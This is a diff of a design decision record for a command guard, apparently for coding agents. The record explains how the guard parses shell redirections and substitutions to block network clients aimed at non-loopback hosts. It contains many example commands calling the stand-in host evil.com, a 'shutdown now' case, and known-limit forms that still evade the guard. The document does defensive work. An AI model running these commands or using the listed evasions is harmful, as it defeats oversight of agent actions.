@@ -3,7 +3,7 @@
 - Status: accepted
 - Date: 2026-11-25
 - Author: Giuseppe Trisciuoglio
-- Issues: [#65](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/65), [#167](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/167), [#179](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/179), [#197](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/197)
+- Issues: [#65](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/65), [#167](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/167), [#179](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/179), [#197](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/197), [#201](https://github.com/giuseppe-trisciuoglio/pi-prevent-destructive-commands/issues/201)
 
 ## Context
 
@@ -81,10 +81,89 @@ Known limits:
   possible NAME.
 - Allowed: `sudo -u function curl http://evil.com` (a user named `function`)
   and `X="a b" 2>&1 curl http://evil.com`.
-- Arguments after a `2>&1` that follows the client are not read
-  (`curl 2>&1 http://evil.com`). Because `2>&1` is no longer read as a
-  separator before a client word, `curl 2>&1 curl http://evil.com` is allowed
-  too.
+- Blocked although only loopback is named: `curl 2>&1 curl http://localhost`.
+  The arguments continue after the redirect, and the first argument word `curl`
+  is itself a URL argument of the client, so it is classified like the host of
+  `curl curl http://localhost`, which is blocked as a single-label external
+  host. The external form `curl 2>&1 curl http://evil.com` is blocked as well.
+- Blocked although only loopback is named: a backtick option value
+  (`curl -X \`echo POST\` http://localhost:3000` reports the value followed by
+  a backtick as an unresolvable target), as on the previous release.
+- Allowed, as on the previous release: a leading redirect whose target holds
+  several substitutions (`>a$(date)b$(id).log eval "curl http://evil.com"`)
+  and an apostrophe target outside double quotes (`> ${x:-it's} curl
+  http://evil.com`) can still hide the command behind them.
+
+A client's arguments do not end at a redirection that follows the client: the
+argument scan skips every redirection together with its whole target word (the
+same forms as before the command), so the target written after it is still
+read (`curl -s 2>&1 http://evil.com`, `wget -q &>o http://evil.com`,
+`ssh 2>&1 evil.com` are blocked, `curl -s 2>&1 http://localhost` stays
+allowed). An input redirection and its target are skipped the same way
+(`curl http://localhost < in.txt` stays allowed), including a numbered
+descriptor glued to the operator (`http 0<in http://evil.com`,
+`ssh 3<in evil.com` are blocked; `ssh -p 22 < in evil.com` keeps `22` as the
+port value because the number is not glued to the operator). An input
+redirection wherever it stands, also right after an option: the scan removes
+it the same way (`curl -s < in.txt http://localhost:3000`,
+`wget -q <<< a http://localhost:3000`, `ssh -v < in.txt localhost ls`,
+`ssh -p 3>&1 22 localhost` and `curl -X 3>&1 POST http://localhost:3000`
+stay allowed, while `ssh -v 0<in.txt evil.com ls` and
+`https -v 0<in.txt http://evil.com` are blocked); `curl -X <in
+<(echo POST) http://evil.com` stays blocked because the process substitution
+supplies the method value. Where the removed redirection was the only thing
+between an option and the next word, that word becomes the option value:
+`curl -X < in http://evil.com` is allowed because no request is made.
+
+An unquoted `$(…)` substitution that occupies an option value no longer ends
+the argument scan: the substitution is part of one word (the shell hands the
+client a single argument, glued pieces such as `$(date +%F).html` and
+mid-word substitutions such as `a$(date)b$(id).html` included) and the
+arguments continue after it. A word that ends with `$` right before the `(`
+of a substitution counts, and a process substitution `<(…)` / `>(…)` that is
+not itself the target of a redirection is one argument word the same way
+(`curl -d @<(echo a) http://localhost:3000` and
+`curl -H <(cat h) http://localhost:3000` stay allowed, while
+`curl http://localhost < <(cat a)` and `curl http://localhost > >(tee o)`
+stay redirects). The substitution is kept as the
+option value (`curl -X $(echo POST) http://localhost:3000` stays allowed)
+and its content is never read as a target, while the request behind it is
+found (`curl -X $(echo POST) http://evil.com`, `curl -sX $(echo POST)
+http://evil.com`, `curl -o $(date +%F).html http://evil.com`,
+`curl -H $(cat header.txt) http://evil.com` and
+`curl -o a$(date)b$(id).html http://evil.com` are blocked);
+`curl -K <(echo a) http://localhost:3000` keeps its previous blocked verdict
+because the process substitution is the config value. A substitution that
+contains its own redirection is still one word: only a nested `(` raises the
+depth when the word end is scanned, so `curl -H $(cat <header.txt)
+http://evil.com` and `curl -H <in $(cat <header.txt) http://evil.com` are
+blocked and their loopback forms stay allowed.
+
+A client written with a relative path in command position is a client too:
+`./bin/curl`, `bin/curl`, `../x/ssh` and `~/bin/curl` are matched on their
+base name when the word is in command position, for every client. The word
+keeps its meaning as an argument (`ls ./bin/curl`, `cd curl/` stay allowed)
+and a script whose name merely starts with a client name is not a client
+(`./curl.sh http://evil.com` stays allowed).
+
+The apostrophe inside a `${…}` expansion read through the word scan is an
+ordinary character, so a redirection target such as `"${x:-it's}"` no longer
+makes the whole scan fail: `> "${x:-it's}" 2>&1 curl http://evil.com` is
+blocked and its loopback form stays allowed.
+
+The shared command-position walk (`src/cwd-tracking.ts`) skips a redirection
+and its whole target word the same way, so a command after a leading redirect
+is found by every rule that asks for the command position, not only by the
+network guard: `>o eval "curl http://evil.com"` and `2>&1 eval
+"curl http://evil.com"` are blocked, while `cmd &>o eval "curl
+http://evil.com"` stays allowed (`eval` is an argument of `cmd`, like
+`echo hi >|o curl http://evil.com`). The walk reads the leading redirect from
+the word scan: the target word of a redirection is only skipped when a real
+word of the same command already stands before the redirect, so `echo a
+2>&1 shutdown now`, `npm test 2>&1 shutdown now` and `echo a >| o shutdown
+now` keep `shutdown` an argument of the earlier command, while `> o shutdown
+now` and `ls | > o shutdown now` run `shutdown` as the command and are
+blocked by the system guard.
 
 - **Only loopback is trusted**: `localhost`, `*.localhost`, `127.0.0.0/8`,
   `::1`, IPv4-mapped `::ffff:127.x.x.x` and `0.0.0.0`. Private networks,
@@ -101,9 +180,20 @@ Known limits:
   `curl -X POST http://localhost:3000` (alone or at the end of a cluster,
   `-sX POST`) is consumed as its option value and is not read as a host, while
   a request to an external host stays blocked with any method. Shell
-  output redirection operators and their destinations are removed before target
-  parsing, so `2>/dev/null`, `1> out.txt` and `2>&1` cannot become phantom hosts.
-  The workdir guard still validates redirection destinations independently.
+  redirections around and between the operands are not request targets: the
+  argument scan skips every redirection together with its target word and
+  continues after it, so a redirection can no longer hide the request
+  (`curl -s 2>&1 http://evil.com`, `curl &>o http://evil.com`,
+  `curl >|o http://evil.com` are blocked), and an unquoted `$(…)`
+  substitution that occupies an option value is one word whose content is
+  never a target while the arguments continue behind it
+  (`curl -X $(echo POST) http://evil.com` is blocked,
+  `curl -X $(echo POST) http://localhost:3000` stays allowed); a process
+  substitution that is not a redirection target is one argument word the
+  same way (`curl -X <(echo POST) http://evil.com` is blocked), and a
+  numbered input descriptor glued to its operator is dropped with the
+  redirection (`http 0<in http://evil.com` is blocked). The workdir guard
+  still validates redirection destinations independently.
 - **Hosts are normalized** through the WHATWG URL parser (`http://<host>`), so
   decimal/hex IPv4 forms (`2130706433`, `0x7f.1`), case and trailing dots do
   not bypass the loopback check. `userinfo@` is stripped
